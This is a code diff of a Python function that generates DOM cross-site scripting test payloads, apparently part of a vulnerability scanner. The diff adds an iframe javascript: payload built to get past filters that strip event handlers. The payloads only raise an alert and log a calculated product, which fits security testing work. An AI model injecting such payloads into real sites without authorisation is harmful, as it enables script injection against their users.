@@ -46,12 +46,14 @@ class Candidate:
 
 def dom_payloads(a: int, b: int) -> list[str]:
     """Payloads for a value a page script writes into the DOM. An `innerHTML` sink
-    never runs a `<script>` element, so event-handler payloads come first. Each one,
-    if it runs, shows the product a*b in an alert and then logs it."""
+    never runs a `<script>` element, so event-handler payloads come first; an iframe
+    with a `javascript:` source is next, for a sink whose filter removes the handlers
+    (BN-6). Each one, if it runs, shows the product a*b in an alert and then logs it."""
     js = f"alert({a}*{b});console.log({a}*{b})"
     return [
         f"<img src=x onerror={js}>",
         f"<svg onload={js}>",
+        f"\"><iframe src=\"javascript:{js}\"></iframe>",
         f"\"><img src=x onerror={js}>",
         f"';{js};//",
         f"javascript:{js}",
